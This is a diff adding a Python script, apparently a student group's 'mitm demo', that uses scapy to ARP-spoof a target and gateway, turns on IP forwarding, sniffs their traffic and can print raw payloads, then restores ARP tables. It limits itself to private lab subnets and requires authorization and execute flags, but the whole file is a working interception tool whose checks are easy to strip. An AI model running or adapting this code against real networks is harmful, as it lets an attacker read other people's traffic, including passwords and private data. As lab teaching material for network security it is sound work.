@@ -1,0 +1,151 @@
+#!/usr/bin/env python3
+import argparse
+import ipaddress
+import os
+from pathlib import Path
+import signal
+import sys
+import threading
+import time
+
+# group 4
+# alex shields, arshdeep singh, chad ervin, keshab mondal
+
+def main():
+    parser = argparse.ArgumentParser(description="our mitm demo")
+    parser.add_argument("--target", required=True)
+    parser.add_argument("--gateway", required=True)
+    parser.add_argument("--interface", required=True)
+    parser.add_argument("--cidr", required=True)
+    parser.add_argument("--duration", type=int, default=30, choices=range(1, 301), metavar="1-300")
+    parser.add_argument("--show-payloads", action="store_true",
+                        help="Print raw payloads between the target and other lab hosts")
+    parser.add_argument("--execute", action="store_true")
+    parser.add_argument("--i-have-authorization", action="store_true")
+    parser.add_argument("--enable-forwarding", action="store_true")
+    args = parser.parse_args()
+
+    try:
+        target = ipaddress.IPv4Address(args.target)
+        gateway = ipaddress.IPv4Address(args.gateway)
+        network = ipaddress.IPv4Network(args.cidr)
+        private = [ipaddress.IPv4Network(n) for n in ("10.0.0.0/8", "172.16.0.0/12", "192.168.0.0/16")]
+        if not 24 <= network.prefixlen <= 30 or not any(network.subnet_of(n) for n in private):
+            raise ValueError("Use a private lab network between /24 and /30.")
+        if target == gateway or any(ip not in network or ip in (network.network_address, network.broadcast_address) for ip in (target, gateway)):
+            raise ValueError("Target and gateway must be different usable addresses in the lab network.")
+    except ValueError as error:
+        parser.error(str(error))
+
+    target, gateway = str(target), str(gateway)
+    print(f"Target: {target} | Gateway: {gateway} | Interface: {args.interface}")
+    if not args.execute:
+        print("Dry run: no packets sent.")
+        return
+    if not (args.i_have_authorization and args.enable_forwarding):
+        parser.error("Active mode requires --i-have-authorization and --enable-forwarding.")
+    if sys.platform != "linux" or os.geteuid() != 0:
+        parser.error("Active mode requires Linux and root privileges.")
+    if args.interface not in os.listdir("/sys/class/net"):
+        parser.error("Unknown network interface.")
+
+    from scapy.all import ARP, Ether, IP, Raw, get_if_hwaddr, sendp, sniff, srp
+
+    def get_mac(ip):
+        replies, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
+                         iface=args.interface, timeout=2, retry=2, verbose=False)
+        if not replies:
+            raise RuntimeError(f"No ARP response from {ip}")
+        return replies[0][1].hwsrc
+
+    def arp_reply(sender_ip, sender_mac, receiver_ip, receiver_mac):
+        return Ether(src=sender_mac, dst=receiver_mac) / ARP(
+            op=2, psrc=sender_ip, hwsrc=sender_mac, pdst=receiver_ip, hwdst=receiver_mac)
+
+    own_mac = get_if_hwaddr(args.interface)
+    target_mac, gateway_mac = get_mac(target), get_mac(gateway)
+    updates = [arp_reply(gateway, own_mac, target, target_mac),
+               arp_reply(target, own_mac, gateway, gateway_mac)]
+    restore = [arp_reply(gateway, gateway_mac, target, target_mac),
+               arp_reply(target, target_mac, gateway, gateway_mac)]
+
+    stop = threading.Event()
+    ready = threading.Event()
+    errors = []
+
+    def print_packet(packet):
+        print(packet.summary(), flush=True)
+        if not args.show_payloads or IP not in packet or Raw not in packet:
+            return
+
+        ip = packet[IP]
+        if target not in (ip.src, ip.dst):
+            return
+        if not all(ipaddress.IPv4Address(addr) in network for addr in (ip.src, ip.dst)):
+            return
+
+        data = bytes(packet[Raw].load)
+        if data:
+            # repr keeps terminal control characters escaped.
+            preview = repr(data[:512])
+            suffix = " (truncated)" if len(data) > 512 else ""
+            print(f"  Payload ({len(data)} bytes): {preview}{suffix}", flush=True)
+
+    def capture():
+        try:
+            while not stop.is_set():
+                sniff(iface=args.interface, filter=f"arp or host {target} or host {gateway}",
+                      prn=print_packet,
+                      store=False, timeout=0.5, started_callback=ready.set)
+        except Exception as error:
+            errors.append(error)
+            stop.set()
+            ready.set()
+
+    forwarding = Path("/proc/sys/net/ipv4/ip_forward")
+    original = forwarding.read_text().strip()
+    worker = threading.Thread(target=capture, daemon=True)
+    changed = False
+
+    def request_stop(*_):
+        stop.set()
+
+    signal.signal(signal.SIGTERM, request_stop)
+    try:
+        worker.start()
+        if not ready.wait(5):
+            raise RuntimeError("Packet capture did not start.")
+        if errors:
+            raise RuntimeError(f"Packet capture failed: {errors[0]}")
+        if stop.is_set():
+            return
+        forwarding.write_text("1\n")
+        print("Capturing packets. Press Ctrl+C to stop.", flush=True)
+        deadline = time.monotonic() + args.duration
+        while not stop.is_set() and time.monotonic() < deadline:
+            changed = True
+            sendp(updates, iface=args.interface, verbose=False)
+            stop.wait(min(2, max(0, deadline - time.monotonic())))
+    except KeyboardInterrupt:
+        pass
+    finally:
+        stop.set()
+        if worker.is_alive():
+            worker.join(timeout=2)
+        try:
+            if changed:
+                sendp(restore, iface=args.interface, count=5, inter=0.15, verbose=False)
+        finally:
+            forwarding.write_text(original + "\n")
+        print("Stopped. Cleanup complete.", flush=True)
+    if errors:
+        raise RuntimeError(f"Packet capture failed: {errors[0]}")
+
+
+if __name__ == "__main__":
+    try:
+        main()
+    except (OSError, RuntimeError, ImportError) as error:
+        sys.exit(f"Error: {error}")
+    except KeyboardInterrupt:
+        sys.exit(130)
